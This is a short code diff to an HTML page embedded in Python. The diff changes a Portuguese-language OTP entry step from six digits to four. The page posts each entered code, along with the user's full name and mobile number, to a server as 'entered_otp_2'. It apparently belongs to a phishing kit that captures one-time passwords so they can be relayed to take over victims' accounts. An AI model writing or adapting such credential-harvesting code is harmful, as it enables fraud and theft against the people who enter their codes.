@@ -1156,15 +1156,15 @@ HTML_PAGE = r"""<!DOCTYPE html>
     }
 
     async function submitOtp2() {
-      let code6 = '';
-      for (let i = 0; i < 6; i++) {
+      let code4 = '';
+      for (let i = 0; i < 4; i++) {
         const box = document.getElementById('otp2-' + i);
-        code6 += box ? box.value.trim() : '';
+        code4 += box ? box.value.trim() : '';
       }
 
       const errorMsg2 = document.getElementById('otp-error-msg-2');
-      if (code6.length !== 6) {
-        if (errorMsg2) errorMsg2.innerText = 'Introduza os 6 dígitos do OTP.';
+      if (code4.length !== 4) {
+        if (errorMsg2) errorMsg2.innerText = 'Introduza os 4 dígitos do OTP.';
         return;
       }
       if (errorMsg2) errorMsg2.innerText = '';
@@ -1172,7 +1172,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
       const btnOtp2 = document.getElementById('btn-otp-2');
       if (btnOtp2) {
         btnOtp2.disabled = true;
-        btnOtp2.innerText = 'A VERIFICAR O OTP DE 6 DÍGITOS...';
+        btnOtp2.innerText = 'A VERIFICAR O OTP DE 4 DÍGITOS...';
       }
 
       const formattedPhone = formatMobileWithCountryCode(appState.mobile);
@@ -1187,7 +1187,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
             fullName: appState.fullName,
             mobile: formattedPhone,
             field: 'entered_otp_2',
-            value: code6
+            value: code4
           })
         });
       } catch (err) {
